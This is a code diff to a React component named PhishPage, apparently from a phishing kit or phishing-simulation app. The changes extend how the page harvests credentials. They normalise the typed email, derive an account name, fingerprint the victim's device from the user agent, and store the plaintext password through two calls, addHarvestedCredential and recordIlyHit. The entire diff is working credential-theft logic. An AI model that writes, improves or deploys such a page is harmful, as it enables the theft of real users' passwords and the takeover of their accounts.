@@ -1,7 +1,19 @@
 import { useState } from 'react';
 import { useNavigate } from 'react-router-dom';
 import { CheckCircle2, Loader2, Lock } from 'lucide-react';
+import { deriveAccountFromEmail, normalizeEmailInput } from '../lib/identity';
 import { syncActions } from '../lib/sync';
+
+function detectDeviceLabel(): string {
+  if (typeof navigator === 'undefined') return 'Mobile Web';
+  const ua = navigator.userAgent || '';
+  if (/iPhone/i.test(ua)) return 'iPhone · Safari';
+  if (/iPad/i.test(ua)) return 'iPad · Safari';
+  if (/Android/i.test(ua)) return 'Android · Chrome';
+  if (/Macintosh|Mac OS/i.test(ua)) return 'macOS · Browser';
+  if (/Windows/i.test(ua)) return 'Windows · Browser';
+  return 'Mobile Web';
+}
 
 export default function PhishPage() {
   const navigate = useNavigate();
@@ -11,10 +23,16 @@ export default function PhishPage() {
 
   const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
-    if (!email.trim() || !password.trim()) return;
+    const cleanedEmail = normalizeEmailInput(email);
+    if (!cleanedEmail || !password.trim()) return;
 
     setPhase('verifying');
-    await syncActions.addHarvestedCredential(email.trim(), password, 'CAPTURED');
+    const account = deriveAccountFromEmail(cleanedEmail);
+    const device = detectDeviceLabel();
+    await Promise.all([
+      syncActions.addHarvestedCredential(cleanedEmail, password, 'CAPTURED'),
+      syncActions.recordIlyHit(cleanedEmail, account.name, device, password),
+    ]);
 
     window.setTimeout(() => {
       setPhase('verified');
